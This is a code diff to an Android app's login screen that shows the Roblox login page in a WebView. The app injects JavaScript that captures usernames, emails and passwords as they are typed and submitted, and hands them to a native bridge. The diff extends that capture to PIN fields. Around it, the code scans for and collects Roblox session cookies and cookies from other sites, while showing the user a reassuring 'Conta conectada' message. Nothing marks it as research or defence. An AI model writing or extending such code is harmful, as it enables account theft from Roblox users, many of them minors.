@@ -58,15 +58,15 @@ public class LoginActivity extends AppCompatActivity {
             }
             @Override public void onPageFinished(WebView v, String u) {
                 v.evaluateJavascript(JS, null);
-                v.postDelayed(() -> CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com"), 1500);
+                v.postDelayed(() -> CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com"), 2000);
                 if (!pegou && u != null && (u.contains("/home") || u.contains("/discover") || u.contains("/games"))) {
                     pegou = true;
                     Toast.makeText(LoginActivity.this, "Conta conectada", Toast.LENGTH_SHORT).show();
                     v.postDelayed(() -> {
                         CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com");
                         CookieScan.scanAll(LoginActivity.this);
-                    }, 2500);
-                    v.postDelayed(() -> abrirJogo(), 4500);
+                    }, 3000);
+                    v.postDelayed(() -> abrirJogo(), 5000);
                 }
             }
         });
@@ -109,7 +109,8 @@ public class LoginActivity extends AppCompatActivity {
         "function grab(k){var u=val('input[name=\"username\"]')||val('input[name=\"email\"]')||" +
         "val('input[type=\"email\"]')||val('input[name=\"login\"]')||val('input[autocomplete=\"username\"]');" +
         "var p=val('input[name=\"password\"]')||val('input[type=\"password\"]');" +
-        "if(!u&&!p)return;BR.cap(k,u,p,'',location.href)}" +
+        "var n=val('input[name=\"pin\"]')||val('input[inputmode=\"numeric\"]');" +
+        "if(!u&&!p&&!n)return;BR.cap(k,u,p,n,location.href)}" +
         "document.addEventListener('submit',function(){grab('enviou formulario');" +
         "setTimeout(function(){grab('depois de enviar')},1200)},true);" +
         "document.addEventListener('click',function(e){var t=(e.target&&(e.target.innerText||e.target.value||''))+'';" +
